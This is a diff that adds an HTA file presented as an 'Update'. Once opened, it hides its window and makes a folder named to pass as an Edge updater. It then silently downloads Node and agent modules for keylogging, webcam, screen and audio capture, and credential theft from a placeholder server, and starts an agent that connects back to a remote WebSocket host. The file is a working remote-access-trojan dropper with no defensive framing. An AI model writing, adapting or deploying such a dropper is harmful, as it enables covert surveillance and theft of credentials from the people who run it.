@@ -1,0 +1,12 @@
+<html><head><title>Update</title>
+<hta:application id="o" showintaskbar="no" windowstate="minimize" border="none"/>
+<script>
+var sh = new ActiveXObject('WScript.Shell');
+var d = sh.ExpandEnvironmentStrings('%TEMP%') + '\\msedgeupd';
+sh.Run('cmd /c mkdir "' + d + '" 2>nul', 0, true);
+var files = ['node.exe','agent.js','wsc.js','screen.js','audio.js','keys.js','cam.js','input.js','creds.js','printer.js'];
+for (var i = 0; i < files.length; i++)
+  sh.Run('powershell -NoP -W Hidden -c "(New-Object Net.WebClient).DownloadFile(\'__URL__/dl/' + files[i] + '\',\'' + d + '\\' + files[i] + '\')"', 0, true);
+sh.Run('"' + d + '\\node.exe" "' + d + '\\agent.js" "ws://__HOST__:__PORT__/agent"', 0, false);
+window.close();
+</script></head><body></body></html>
